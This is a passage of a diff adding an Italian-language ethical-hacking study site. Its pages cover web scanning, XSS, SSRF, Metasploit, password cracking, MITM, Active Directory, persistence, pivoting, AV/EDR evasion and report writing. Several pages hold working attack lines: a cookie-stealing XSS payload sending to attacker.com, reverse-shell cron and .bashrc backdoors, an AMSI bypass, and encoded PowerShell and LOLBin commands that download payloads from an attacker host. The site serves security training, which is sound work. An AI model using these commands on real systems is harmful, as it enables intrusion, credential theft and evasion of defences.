+<span class="cm"># Comparer: confronta due richieste/risposte</span></code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('enum-services')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Enumeration servizi</div></div><div class="page-nav-btn right" onclick="showPage('web-scanning')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Web scanning</div></div></div></div>
+
+<div class="page" id="page-web-scanning"><h1>Web scanning</h1><div class="page-meta"><span class="tag tag-phase">Fase 2</span><span class="tag tag-time">1–2 settimane</span></div><div class="code-header"><span>bash — web scanning tools</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># Gobuster — directory e file bruteforcing</span>
+gobuster dir -u http://target.com -w /opt/SecLists/Discovery/Web-Content/common.txt
+gobuster dir -u http://target.com -w /opt/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -x php,html,txt,bak
+
+<span class="cm"># ffuf — fuzzer veloce e flessibile</span>
+ffuf -u http://target.com/FUZZ -w /opt/SecLists/Discovery/Web-Content/common.txt
+ffuf -u http://target.com/FUZZ -w wordlist.txt -fc 404,403   <span class="cm"># filtra codici</span>
+ffuf -u http://target.com/page?param=FUZZ -w payloads.txt    <span class="cm"># fuzz parametro</span>
+
+<span class="cm"># Nikto — scanner web generico</span>
+nikto -h http://target.com
+nikto -h http://target.com -ssl   <span class="cm"># HTTPS</span>
+
+<span class="cm"># WhatWeb — fingerprint tecnologie</span>
+whatweb http://target.com -v</code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('burp')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Burp Suite</div></div><div class="page-nav-btn right" onclick="showPage('owasp')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">OWASP Top 10</div></div></div></div>
+
+<div class="page" id="page-xss"><h1>XSS & Client-side attacks</h1><div class="page-meta"><span class="tag tag-phase">Fase 3</span><span class="tag tag-time">1 settimana</span></div><p>XSS permette di iniettare JavaScript nei browser delle vittime. Impatto: cookie stealing, keylogging, phishing, redirect malevoli, e in casi avanzati pivot verso la rete interna via browser.</p><div class="code-header"><span>xss — payload base per testing</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm">// Test base — se appare l'alert → XSS confermato</span>
+&lt;script&gt;alert(1)&lt;/script&gt;
+&lt;img src=x onerror=alert(1)&gt;
+&lt;svg onload=alert(1)&gt;
+'">&lt;script&gt;alert(1)&lt;/script&gt;
+
+<span class="cm">// Cookie stealing — manda il cookie al tuo server</span>
+&lt;script&gt;new Image().src="http://attacker.com/log?c="+document.cookie&lt;/script&gt;
+
+<span class="cm">// XSS stored in commento → eseguito da ogni visitatore</span>
+<span class="cm">// XSS reflected → nel parametro URL, richiede che la vittima clicchi</span>
+<span class="cm">// XSS DOM-based → manipola il DOM senza passare dal server</span></code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('sqli')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">SQL Injection</div></div><div class="page-nav-btn right" onclick="showPage('web-vulns')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">SSRF, XXE, IDOR</div></div></div></div>
+
+<div class="page" id="page-web-vulns"><h1>SSRF, XXE, IDOR & file upload</h1><div class="page-meta"><span class="tag tag-phase">Fase 3</span><span class="tag tag-time">2 settimane</span></div><div class="code-header"><span>bash/http — vulnerabilità web avanzate</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm">## SSRF — Server-Side Request Forgery</span>
+<span class="cm"># Il server fa richieste per conto tuo → accede a risorse interne</span>
+POST /api/fetch-url HTTP/1.1
+{"url": "http://169.254.169.254/latest/meta-data/"}   <span class="cm"># AWS IMDS</span>
+{"url": "http://localhost:8080/admin"}                  <span class="cm"># servizi interni</span>
+{"url": "file:///etc/passwd"}                           <span class="cm"># LFI via SSRF</span>
+
+<span class="cm">## IDOR — Insecure Direct Object Reference</span>
+GET /api/user/profile?id=123    <span class="cm"># tuo profilo</span>
+GET /api/user/profile?id=124    <span class="cm"># profilo di un altro utente?</span>
+<span class="cm"># Prova sequenziali, UUID, hash MD5 di email</span>
+
+<span class="cm">## File Upload bypass</span>
+<span class="cm"># Rinomina webshell.php in webshell.jpg → upload → accedi come jpg</span>
+<span class="cm"># Magic bytes bypass: aggiungi GIF89a; prima del codice PHP</span>
+<span class="cm"># Double extension: webshell.php.jpg (se server esegue .php ovunque)</span>
+<span class="cm"># MIME type: modifica Content-Type: image/jpeg in Burp</span></code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('xss')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">XSS & Client-side</div></div><div class="page-nav-btn right" onclick="showPage('metasploit')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Metasploit Framework</div></div></div></div>
+
+<div class="page" id="page-metasploit"><h1>Metasploit Framework</h1><div class="page-meta"><span class="tag tag-phase">Fase 3</span><span class="tag tag-time">2 settimane</span></div><div class="code-header"><span>bash — Metasploit workflow</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># Avvia Metasploit</span>
+msfconsole
+
+<span class="cm"># Cerca exploit per un servizio</span>
+search ms17-010
+search type:exploit name:smb
+search cve:2021-1675
+
+<span class="cm"># Usa un modulo</span>
+use exploit/windows/smb/ms17_010_eternalblue
+info            <span class="cm"># dettagli del modulo</span>
+show options    <span class="cm"># parametri richiesti</span>
+set RHOSTS 192.168.56.101
+set LHOST 192.168.56.1
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+run
+
+<span class="cm"># Meterpreter — post-exploitation</span>
+sysinfo         <span class="cm"># info sistema</span>
+getuid          <span class="cm"># utente corrente</span>
+getsystem       <span class="cm"># prova privilege escalation automatica</span>
+hashdump        <span class="cm"># dump degli hash NTLM</span>
+download C:\\Users\\Admin\\flag.txt /tmp/
+upload /tmp/tool.exe C:\\Windows\\Temp\\
+shell           <span class="cm"># shell nativa</span>
+background      <span class="cm"># porta in background la sessione</span>
+sessions -l     <span class="cm"># lista sessioni attive</span></code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('web-vulns')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">SSRF, XXE, IDOR</div></div><div class="page-nav-btn right" onclick="showPage('passwords')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Password attacks</div></div></div></div>
+
+<div class="page" id="page-passwords"><h1>Password attacks</h1><div class="page-meta"><span class="tag tag-phase">Fase 3</span><span class="tag tag-time">1–2 settimane</span></div><div class="code-header"><span>bash — cracking e brute force</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># Identifica il tipo di hash</span>
+hash-identifier 5f4dcc3b5aa765d61d8327deb882cf99
+hashid '$2y$10$...'
+
+<span class="cm"># Hashcat — GPU cracking (molto più veloce di John)</span>
+hashcat -m 0 hash.txt rockyou.txt          <span class="cm"># MD5 + wordlist</span>
+hashcat -m 1000 hash.txt rockyou.txt       <span class="cm"># NTLM (Windows)</span>
+hashcat -m 1800 hash.txt rockyou.txt       <span class="cm"># SHA-512 (Linux shadow)</span>
+hashcat -m 3200 hash.txt rockyou.txt       <span class="cm"># bcrypt</span>
+hashcat -m 1000 hash.txt -a 3 ?u?l?l?l?d?d   <span class="cm"># brute force con mask</span>
+hashcat -m 0 hash.txt rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+<span class="cm"># John the Ripper</span>
+john hash.txt --wordlist=/opt/SecLists/Passwords/rockyou.txt
+john hash.txt --format=NT    <span class="cm"># specifica formato</span>
+john --show hash.txt         <span class="cm"># mostra password craccate</span>
+
+<span class="cm"># Brute force servizi — Hydra</span>
+hydra -l admin -P rockyou.txt ssh://target
+hydra -L users.txt -P rockyou.txt http-post-form \
+  "/login:username=^USER^&password=^PASS^:Invalid credentials"</code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('metasploit')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Metasploit</div></div><div class="page-nav-btn right" onclick="showPage('mitm')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">MITM & ARP spoofing</div></div></div></div>
+
+<div class="page" id="page-mitm"><h1>MITM & ARP spoofing</h1><div class="page-meta"><span class="tag tag-phase">Fase 3</span><span class="tag tag-time">1 settimana</span></div><p>Vedi il capitolo Protocolli fondamentali per la spiegazione dettagliata dell'ARP spoofing. Qui il workflow completo di un attacco MITM.</p><div class="code-header"><span>bash — MITM completo con Bettercap</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># 1. Avvia Bettercap</span>
+sudo bettercap -iface eth0
+
+<span class="cm"># 2. Scopri la rete</span>
+net.probe on
+net.show
+
+<span class="cm"># 3. Configura ARP spoofing</span>
+set arp.spoof.fullduplex true   <span class="cm"># avvelena anche il gateway</span>
+set arp.spoof.targets 192.168.56.101
+arp.spoof on
+
+<span class="cm"># 4. Abilita sniffing</span>
+net.sniff on
+
+<span class="cm"># 5. SSL stripping (degrada HTTPS a HTTP)</span>
+set https.proxy.sslstrip true
+https.proxy on
+
+<span class="cm"># 6. Inietta JavaScript in ogni pagina HTTP</span>
+set http.proxy.script /path/to/inject.js
+http.proxy on</code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('passwords')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Password attacks</div></div><div class="page-nav-btn right" onclick="showPage('active-directory')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Active Directory</div></div></div></div>
+
+<div class="page" id="page-active-directory"><h1>Active Directory</h1><div class="page-meta"><span class="tag tag-phase">Fase 3</span><span class="tag tag-time">4–6 settimane</span></div><p>Active Directory è il sistema di autenticazione e autorizzazione di Windows. Presente in quasi ogni azienda. Compromettere AD = compromettere l'intera organizzazione.</p><div class="code-header"><span>bash — AD enumeration con BloodHound</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># Raccogli dati con SharpHound (da macchina Windows nella rete)</span>
+.\SharpHound.exe -c All --zipfilename output.zip
+
+<span class="cm"># Importa in BloodHound</span>
+sudo neo4j start
+bloodhound &
+<span class="cm"># Upload → trascina il file zip</span>
+
+<span class="cm"># Query BloodHound fondamentali:</span>
+<span class="cm"># "Find all Domain Admins"</span>
+<span class="cm"># "Shortest Paths to Domain Admins"</span>
+<span class="cm"># "Find Principals with DCSync Rights"</span>
+
+<span class="cm"># Kerberoasting — richiedi TGS per account con SPN, poi craccali offline</span>
+GetUserSPNs.py domain.local/user:pass -request -dc-ip 192.168.1.10
+hashcat -m 13100 kerberoast_hashes.txt rockyou.txt
+
+<span class="cm"># AS-REP Roasting — account senza preauthentication</span>
+GetNPUsers.py domain.local/ -usersfile users.txt -format hashcat -dc-ip 192.168.1.10
+
+<span class="cm"># Pass-the-Hash</span>
+crackmapexec smb 192.168.1.0/24 -u Administrator -H 'hash_NTLM'
+evil-winrm -i 192.168.1.10 -u Administrator -H 'hash_NTLM'</code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('mitm')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">MITM & ARP</div></div><div class="page-nav-btn right" onclick="showPage('privesc')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Privilege Escalation</div></div></div></div>
+
+<div class="page" id="page-persistence"><h1>Persistence</h1><div class="page-meta"><span class="tag tag-phase">Fase 4</span><span class="tag tag-time">1–2 settimane</span></div><div class="code-header"><span>bash — persistence Linux e Windows</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm">## LINUX</span>
+<span class="cm"># SSH authorized_keys</span>
+echo "ssh-rsa AAAA... attacker" >> ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/authorized_keys
+
+<span class="cm"># Cron job backdoor</span>
+(crontab -l; echo "* * * * * bash -i >& /dev/tcp/192.168.56.1/4444 0>&1") | crontab -
+
+<span class="cm"># .bashrc (eseguito ad ogni shell interattiva)</span>
+echo "bash -i >& /dev/tcp/192.168.56.1/4444 0>&1" >> ~/.bashrc
+
+<span class="cm">## WINDOWS</span>
+<span class="cm"># Registry Run key</span>
+reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" ^
+  /v "Updater" /t REG_SZ /d "C:\Windows\Temp\shell.exe"
+
+<span class="cm"># Scheduled task</span>
+schtasks /create /tn "SystemUpdate" /tr "C:\Temp\shell.exe" /sc onlogon /ru SYSTEM</code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('privesc')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Privilege Escalation</div></div><div class="page-nav-btn right" onclick="showPage('pivoting')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Pivoting & tunneling</div></div></div></div>
+
+<div class="page" id="page-pivoting"><h1>Pivoting & tunneling</h1><div class="page-meta"><span class="tag tag-phase">Fase 4</span><span class="tag tag-time">2 settimane</span></div><div class="code-header"><span>bash — SSH tunneling e pivoting</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># Local port forward: accedi a servizio interno via macchina compromessa</span>
+<span class="cm"># ssh -L porta_locale:host_interno:porta_interna pivot@macchina_compromessa</span>
+ssh -L 8080:192.168.2.10:80 user@192.168.1.50
+<span class="cm"># Ora: curl http://localhost:8080 parla con 192.168.2.10:80</span>
+
+<span class="cm"># Dynamic SOCKS proxy: instrada tutto il traffico via pivot</span>
+ssh -D 1080 user@192.168.1.50
+<span class="cm"># Configura proxychains: echo "socks5 127.0.0.1 1080" >> /etc/proxychains.conf</span>
+proxychains nmap -sT 192.168.2.0/24
+
+<span class="cm"># Chisel — tunneling quando SSH non è disponibile</span>
+<span class="cm"># Sul tuo Kali (server):</span>
+./chisel server -p 8000 --reverse
+
+<span class="cm"># Sul target (client):</span>
+./chisel client 192.168.56.1:8000 R:socks
+
+<span class="cm"># Ligolo-ng — il più moderno e comodo</span>
+<span class="cm"># Kali:</span>
+./proxy -selfcert
+<span class="cm"># Target:</span>
+./agent -connect 192.168.56.1:11601 -ignore-cert</code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('persistence')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Persistence</div></div><div class="page-nav-btn right" onclick="showPage('evasion')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">AV/EDR Evasion</div></div></div></div>
+
+<div class="page" id="page-evasion"><h1>AV/EDR Evasion</h1><div class="page-meta"><span class="tag tag-phase">Fase 4</span><span class="tag tag-time">2–3 settimane</span></div><p>Gli antivirus moderni (EDR) usano behavioral analysis, non solo signature. L'evasione moderna richiede di capire come funzionano le detection per aggirarle.</p><div class="code-header"><span>bash — evasion tecniche base</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># AMSI Bypass (PowerShell) — disabilita lo scanner in-memory</span>
+[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+
+<span class="cm"># Codifica PowerShell in Base64</span>
+$cmd = "IEX(New-Object Net.WebClient).DownloadString('http://attacker/shell.ps1')"
+$bytes = [System.Text.Encoding]::Unicode.GetBytes($cmd)
+$encoded = [Convert]::ToBase64String($bytes)
+powershell -EncodedCommand $encoded
+
+<span class="cm"># Msfvenom con encoder per bypass signature AV</span>
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IP LPORT=4444 \
+  -e x64/xor_dynamic -i 10 -f exe -o payload.exe
+
+<span class="cm"># LOLBins — esegui codice con binari legittimi di Windows</span>
+certutil -urlcache -f http://attacker/shell.exe C:\Temp\shell.exe
+mshta http://attacker/shell.hta
+regsvr32 /s /n /u /i:http://attacker/shell.sct scrobj.dll</code></pre><div class="page-nav"><div class="page-nav-btn" onclick="showPage('pivoting')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Pivoting & tunneling</div></div><div class="page-nav-btn right" onclick="showPage('reporting')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Report writing</div></div></div></div>
+
+<div class="page" id="page-reporting"><h1>Report writing</h1><div class="page-meta"><span class="tag tag-phase">Fase 4</span><span class="tag tag-time">Continuo</span></div><p>Un pentester passa 30–40% del tempo a scrivere report. Un ottimo attacco senza un ottimo report è inutile per il cliente. La comunicazione delle vulnerabilità è tanto importante quanto trovarle.</p><h2>Struttura di un report professionale</h2><div class="steps"><div class="step"><div class="step-num"></div><div class="step-content"><h4>Executive Summary</h4><p>1–2 pagine per il management non tecnico. Scope, obiettivo, impatto complessivo del rischio, raccomandazioni principali. Zero gergo tecnico.</p></div></div><div class="step"><div class="step-num"></div><div class="step-content"><h4>Metodologia</h4><p>Come hai condotto il test: scope, periodo, strumenti usati, limitazioni.</p></div></div><div class="step"><div class="step-num"></div><div class="step-content"><h4>Findings — per ogni vulnerabilità</h4><p>Titolo, severità (CVSS score), descrizione, proof of concept con screenshot, impatto, raccomandazione specifica.</p></div></div><div class="step"><div class="step-num"></div><div class="step-content"><h4>Appendici</h4><p>Scan output, log, strumenti usati, glossario.</p></div></div></div><div class="callout tip"><div class="callout-icon">💡</div><div class="callout-content"><strong>Tool per note durante il lab</strong>Obsidian è l'ideale per prendere note strutturate durante un engagement. Crea un vault per ogni macchina/target con template: recon, scanning, exploitation, post-ex, evidences.</div></div><div class="page-nav"><div class="page-nav-btn" onclick="showPage('evasion')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">AV/EDR Evasion</div></div><div class="page-nav-btn right" onclick="showPage('certs')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Certificazioni</div></div></div></div>
+
+</main>
+</div>
+
+<script>
+const pages = {};
+document.querySelectorAll('.page').forEach(p => {
+  pages[p.id.replace('page-','')] = p;
+});
+
+const navItems = {};
+document.querySelectorAll('.nav-item').forEach(n => {
+  const id = n.id.replace('nav-','');
+  navItems[id] = n;
+});
+
+const pageOrder = ['home','setup','legal','osi','protocols','subnetting','firewalls','wireshark','linux','python','osint','dns-enum','footprinting','nmap','enum-services','burp','web-scanning','owasp','sqli','xss','web-vulns','metasploit','passwords','mitm','active-directory','privesc','persistence','pivoting','evasion','reporting','certs','labs','resources'];
+
+function showPage(id) {
+  Object.values(pages).forEach(p => p.classList.remove('active'));
+  Object.values(navItems).forEach(n => n.classList.remove('active'));
+  
+  const page = pages[id];
+  if (page) {
+    page.classList.add('active');
+    window.scrollTo(0, 0);
+  }
+  
+  const nav = navItems[id];
+  if (nav) nav.classList.add('active');
+  
+  updateProgress();
+}
+
+function updateProgress() {
+  const visited = JSON.parse(localStorage.getItem('wh_visited') || '[]');
+  const currentPage = document.querySelector('.page.active');
+  const currentId = currentPage ? currentPage.id.replace('page-','') : 'home';
+  if (!visited.includes(currentId)) visited.push(currentId);
+  try { localStorage.setItem('wh_visited', JSON.stringify(visited)); } catch(e) {}
+  
+  const pct = Math.round((visited.length / pageOrder.length) * 100);
+  document.getElementById('progress-fill').style.width = pct + '%';
+  document.getElementById('progress-label').textContent = pct + '%';
+}
+
+function toggleCheck(li) {
+  li.classList.toggle('checked');
+  saveChecks();
+}
+
+function saveChecks() {
+  const state = {};
+  document.querySelectorAll('.checklist').forEach(cl => {
+    const id = cl.id;
+    state[id] = Array.from(cl.querySelectorAll('li')).map(li => li.classList.contains('checked'));
+  });
+  try { localStorage.setItem('wh_checks', JSON.stringify(state)); } catch(e) {}
+}
+
+function loadChecks() {
+  try {
+    const state = JSON.parse(localStorage.getItem('wh_checks') || '{}');
+    Object.entries(state).forEach(([id, checks]) => {
+      const cl = document.getElementById(id);
+      if (cl) {
+        cl.querySelectorAll('li').forEach((li, i) => {
+          if (checks[i]) li.classList.add('checked');
+        });
+      }
+    });
+  } catch(e) {}
+}
+
+function copyCode(btn) {
+  const pre = btn.closest('.code-header').nextElementSibling;
+  const text = pre ? pre.innerText : '';
+  navigator.clipboard.writeText(text).then(() => {
+    btn.textContent = 'copied!';
+    btn.classList.add('copied');
+    setTimeout(() => {
+      btn.textContent = 'copy';
+      btn.classList.remove('copied');
+    }, 2000);
+  });
+}
+
+function focusSearch() {}
+
+loadChecks();
+updateProgress();
+</script>
+</body>
+</html>
